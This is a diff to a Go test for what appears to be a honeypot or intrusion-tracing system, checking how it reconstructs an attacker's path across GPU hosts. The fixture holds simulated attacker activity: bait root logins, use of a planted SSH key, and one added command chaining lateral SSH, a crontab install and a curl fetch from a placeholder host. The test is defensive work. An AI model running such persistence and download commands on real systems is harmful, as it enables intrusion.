@@ -25,7 +25,7 @@ func TestTheWayThroughTheSite(t *testing.T) {
 	used := func(name string) event.Event {
 		return event.Event{Kind: event.BaitUsed, Data: map[string]any{"bait": name, "in": "a login", "why": "it used it from its file here", "taken_where": "ssh -i key gpu-2"}}
 	}
-	tale(j, from, "a", began, event.Event{Kind: "ssh.kex", Client: "SSH-2.0-Go", Data: map[string]any{"hassh": "aaaa"}}, login("root", "x", false), login("root", "hunter2", true), runs("ssh -i key gpu-2"))
+	tale(j, from, "a", began, event.Event{Kind: "ssh.kex", Client: "SSH-2.0-Go", Data: map[string]any{"hassh": "aaaa"}}, login("root", "x", false), login("root", "hunter2", true), runs("ssh -i key gpu-2 'nvidia-smi; crontab x'; curl https://git.$D/x"))
 	tale(j, from, "b", began.Add(10*time.Second), open("gpu-2", "a"), on("gpu-2", used("SSH private key of ann")), on("gpu-2", key("SHA256:ours")), on("gpu-2", runs("uname -a")),
 		on("gpu-2", event.Event{Kind: "slurm.job", Command: "sbatch x.sh", Data: map[string]any{"tool": "sbatch"}}))
 	tale(j, from, "c", began.Add(20*time.Second), open("gpu-3", "b"), on("gpu-3", login("root", "wrong", false)), on("gpu-3", login("root", "typed", true)))
@@ -47,6 +47,9 @@ func TestTheWayThroughTheSite(t *testing.T) {
 	}
 	var way []string
 	for _, s := range p.Trail {
+		if s.Machine == "" && slices.ContainsFunc(s.What, func(w string) bool { return w == "looked at the GPUs" || w == "put jobs in cron" || w == fetches }) {
+			t.Errorf("done on the first machine: %q", s.What)
+		}
 		if s.Machine != "" {
 			way = append(way, s.Through+" > "+s.Machine+" "+s.As+": "+strings.Join(s.What, ", "))
 		}
